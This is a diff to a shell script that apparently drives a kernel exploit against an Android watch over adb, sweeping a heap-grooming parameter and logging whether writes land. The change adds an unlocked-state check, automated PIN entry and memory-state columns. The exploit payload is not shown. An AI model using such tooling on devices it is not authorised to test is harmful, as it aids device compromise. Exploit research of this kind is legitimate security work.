@@ -78,7 +78,7 @@ mkdir -p "$OUT"
 PUSH_ROOT="$(printf '%s' "$ROOT" | sed 's|^/\([a-zA-Z]\)/|\U\1:/|')"
 PUSH_OUT_DIR="$PUSH_ROOT/$(basename "$OUT")"
 CSV="$OUT/sweep.csv"
-echo "ts,presteal_pairs,attempt,verdict,t_s,settled_churn,writes_landed,route_won,panicsite" > "$CSV"
+echo "ts,presteal_pairs,attempt,verdict,t_s,settled_churn,settle_metric,settle_cap,memfree_kb,procs,writes_landed,route_won,panicsite" > "$CSV"
 
 sh_() { timeout 60 adb shell "$1" 2>&1 | tr -d '\r'; }
 online() { [ "$(timeout 5 adb get-state 2>/dev/null | tr -d '\r')" = "device" ]; }
@@ -98,8 +98,65 @@ health_gate() {
   echo "[health] $(sh_ 'getenforce') $bt"
 }
 
+# ---- DELIVERY REGIME: AFU -----------------------------------------------------
+# THE DELIVERY PREMISE IS AFU (the user has unlocked at least once since boot),
+# not BFU.  The two regimes are not comparable: after a fresh boot the watch is
+# quiet and its free pool is healthy, while in the state the device is actually
+# shipped in the user's apps are up and the free memory is fragmented -- and that
+# fragmentation is precisely what makes the reclaim's rendezvous hard.  A batch
+# that silently runs at BFU therefore reports a number for a regime nobody uses.
+# (Caught by Steve, 2026-10-07: every batch up to and including the 1/4 run had
+# been measured at BFU, because this script only ever waited for
+# sys.boot_completed, which is true at BFU too.)
+# So: refuse, or unlock, but never guess which regime we are in.
+AFU="${AFU:-1}"
+UNLOCK_PIN="${UNLOCK_PIN:-}"
+# The AFU marker ON THIS DEVICE.  `sys.user.0.ce_available` is what the older
+# notes quote, but this unit does not define that property at all (it reads
+# empty), so a gate keyed on it could never pass -- it would have refused every
+# batch instead of measuring one.  `dumpsys user`'s State is the authoritative
+# one and is what `hunt.sh` already uses: RUNNING_UNLOCKED means CE storage has
+# been mounted at least once since boot, i.e. after-first-unlock, and it STAYS
+# that way when the screen is re-locked (only a reboot returns it to
+# RUNNING_LOCKED).  ce_available is still accepted when it happens to exist.
+afu_state() {
+  local st ce
+  st="$(sh_ "dumpsys user 2>/dev/null | sed -n 's/.*State: \(RUNNING_[A-Z]*\).*/\1/p' | head -1" | tr -d ' \r')"
+  ce="$(sh_ 'getprop sys.user.0.ce_available' | tr -d ' \r')"
+  case "$st:$ce" in
+    RUNNING_UNLOCKED:*) printf 'AFU (%s)' "$st" ;;
+    *:true)             printf 'AFU (ce_available=true)' ;;
+    RUNNING_LOCKED:*)   printf 'BFU (%s)' "$st" ;;
+    *)                  printf 'UNKNOWN (state=%s ce=%s)' "${st:-?}" "${ce:-?}" ;;
+  esac
+}
+ensure_afu() {
+  [ "$AFU" = "1" ] || return 0
+  local i s
+  for i in $(seq 1 24); do
+    s="$(afu_state)"
+    case "$s" in AFU*) return 0 ;; esac
+    if [ -n "$UNLOCK_PIN" ]; then
+      sh_ 'input keyevent 224'       >/dev/null 2>&1
+      sh_ 'input keyevent 82'        >/dev/null 2>&1
+      sh_ 'wm dismiss-keyguard'      >/dev/null 2>&1
+      sh_ "input text $UNLOCK_PIN"   >/dev/null 2>&1
+      sh_ 'input keyevent 66'        >/dev/null 2>&1
+    fi
+    sleep 5
+  done
+  echo "REFUSING: device is not AFU after 120s -- $s"
+  echo "          The delivery premise is AFU (the Shizuku route cannot even run"
+  echo "          at BFU).  Set UNLOCK_PIN=<pin> so this script can unlock, or"
+  echo "          AFU=0 to measure BFU deliberately."
+  exit 7
+}
+
 # ---- device assertion ---------------------------------------------------------
 [ "$(sh_ 'getprop ro.product.device')" = "dace" ] || { echo "REFUSING: not dace"; exit 5; }
+echo "[regime] $(afu_state) AFU=$AFU unlock_pin=$([ -n "$UNLOCK_PIN" ] && echo set || echo unset)"
+ensure_afu
+echo "[regime] confirmed $(afu_state) procs=$(sh_ 'ls -d /proc/[0-9]* 2>/dev/null | wc -l' | tr -d ' \r') $(sh_ 'grep -m1 ^MemFree /proc/meminfo' | tr -d '\r ')"
 adb push "$ROOT/dev-run208.sh" /data/local/tmp/run.sh >/dev/null 2>&1
 sh_ 'chmod 755 /data/local/tmp/run.sh; sync' >/dev/null
 
@@ -142,6 +199,7 @@ for v in $VALUES; do
 
   for a in $(seq 1 "$PER_VAL"); do
     wait_device || { echo "[abort] device never came back"; exit 3; }
+    ensure_afu
     health_gate
     # A stray payload from an earlier (killed) attempt keeps its sockets, its
     # memory footprint and -- worse -- the per-CPU order-2 pools this exploit's
@@ -234,11 +292,22 @@ for v in $VALUES; do
     sh_ "cat $LOG" > "$OUT/presteal$v-a$a.log" 2>/dev/null
     adb shell "cat $NATIVE" > "$OUT/presteal$v-a$a.native.log" 2>/dev/null
     adb shell 'cat /sys/fs/pstore/dmesg-ramoops-0' > "$OUT/presteal$v-a$a.ramoops.txt" 2>/dev/null
+    sett="$(grep -hm1 'settle\] firing' "$OUT/presteal$v-a$a.log" 2>/dev/null | sed -n 's/.*firing: [^=]*=\(-\{0,1\}[0-9][0-9]*\).*/\1/p')"
+    # A settle that burned its cap did NOT actually wait for quiet.  That
+    # distinction used to be invisible in the archive, and it is the one thing
+    # that decides whether a run is a measurement of the exploit or a
+    # measurement of the machine's churn.  The payload now says so explicitly.
+    scap="$(grep -hm1 'settle\] firing' "$OUT/presteal$v-a$a.log" 2>/dev/null | grep -c '\[CAP')"
+    smetric="$(grep -hm1 'settle\] churn metric' "$OUT/presteal$v-a$a.log" 2>/dev/null | sed -n 's/.*metric = //p')"
+    # REGIME, recorded per attempt, because this is the field that silently made
+    # a whole day of numbers meaningless: BFU runs sit at 175-240 MB MemFree,
+    # AFU runs at 20-32 MB, and nothing in the old CSV distinguished them.
+    mf="$(grep -ahom1 'memfree=[0-9]* kB' "$OUT/presteal$v-a$a.log" 2>/dev/null | grep -o '[0-9]*')"
+    pr="$(grep -ahom1 'procs=[0-9]*' "$OUT/presteal$v-a$a.log" 2>/dev/null | grep -o '[0-9]*')"
     w="$(grep -c 'write LANDED' "$OUT/presteal$v-a$a.log" 2>/dev/null || echo 0)"
     rw="$(grep -c 'mcast route won' "$OUT/presteal$v-a$a.log" 2>/dev/null || echo 0)"
-    sett="$(grep -hm1 'settle\] firing' "$OUT/presteal$v-a$a.log" 2>/dev/null | grep -oE 'vmstat-pages/s=[0-9]+' | cut -d= -f2)"
-    echo "   -> $res (t=${t}s) writes_landed=$w route_won=$rw settled=${sett:-?} pc=${pc:-?}"
-    printf '%s,%s,%s,%s,%s,%s,%s,%s,"%s"\n' "$(date '+%Y-%m-%dT%H:%M:%S')" "$v" "$a" "$res" "$t" "${sett:-?}" "$w" "$rw" "${pc:-?}" >> "$CSV"
+    echo "   -> $res (t=${t}s) writes_landed=$w route_won=$rw settled=${sett:-?} (metric=${smetric:-?} cap=$scap) memfree=${mf:-?}kB procs=${pr:-?} pc=${pc:-?}"
+    printf '%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,"%s"\n' "$(date '+%Y-%m-%dT%H:%M:%S')" "$v" "$a" "$res" "$t" "${sett:-?}" "${smetric:-?}" "$scap" "${mf:-?}" "${pr:-?}" "$w" "$rw" "${pc:-?}" >> "$CSV"
 
     if [ "$res" = "DOORS-OPEN" ]; then
       echo "[sweep] *** DOORS OPEN *** (presteal=$v) -- stopping so the window can be used"
